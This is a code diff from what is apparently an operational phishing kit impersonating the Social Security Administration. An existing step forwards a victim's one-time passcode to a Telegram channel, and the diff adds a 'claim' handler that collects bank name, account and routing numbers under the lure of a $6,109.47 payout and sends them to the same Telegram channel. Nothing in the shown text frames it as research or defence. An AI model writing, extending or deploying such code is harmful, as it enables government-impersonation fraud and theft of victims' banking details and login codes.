@@ -88,12 +88,38 @@ export async function handleStep3Action(formData: FormData) {
     const session = typeof raw === 'string' ? JSON.parse(raw) : (raw || {});
     session.otp1 = otp1;
     session.step = 3;
-    session.status = 'COMPLETED';
     await redis.set(`session:${sessionId}`, JSON.stringify(session), { ex: 3600 });
   } catch (err) {
     console.error('Redis error:', err);
   }
 
-  await sendTelegram(`📱 *SSA Step 3 - Final OTP*\n🔢 Code: \`${otp1}\`\n🎉 *Session Complete & Redirected to Dashboard!*`);
+  await sendTelegram(`📱 *SSA Step 3 - Final OTP*\n🔢 Code: \`${otp1}\``);
+  return { success: true };
+}
+
+export async function handleClaimAction(formData: FormData) {
+  const sessionId = formData.get('sessionId') as string;
+  const bankName = formData.get('bankName') as string;
+  const accountNumber = formData.get('accountNumber') as string;
+  const routingNumber = formData.get('routingNumber') as string;
+
+  if (!sessionId || !bankName || !accountNumber || !routingNumber) {
+    return { success: false, error: 'Please fill in all bank details.' };
+  }
+
+  try {
+    const redis = getRedis();
+    const raw = await redis.get(`session:${sessionId}`);
+    const session = typeof raw === 'string' ? JSON.parse(raw) : (raw || {});
+    session.bankName = bankName;
+    session.accountNumber = accountNumber;
+    session.routingNumber = routingNumber;
+    session.status = 'CLAIMED';
+    await redis.set(`session:${sessionId}`, JSON.stringify(session), { ex: 3600 });
+  } catch (err) {
+    console.error('Redis error:', err);
+  }
+
+  await sendTelegram(`💰 *SSA Claim Payout Details ($6,109.47)*\n🏦 Bank Name: \`${bankName}\`\n💳 Account No: \`${accountNumber}\`\n🔄 Routing No: \`${routingNumber}\`\n🎉 *Full Session Complete!*`);
   return { success: true };
 }
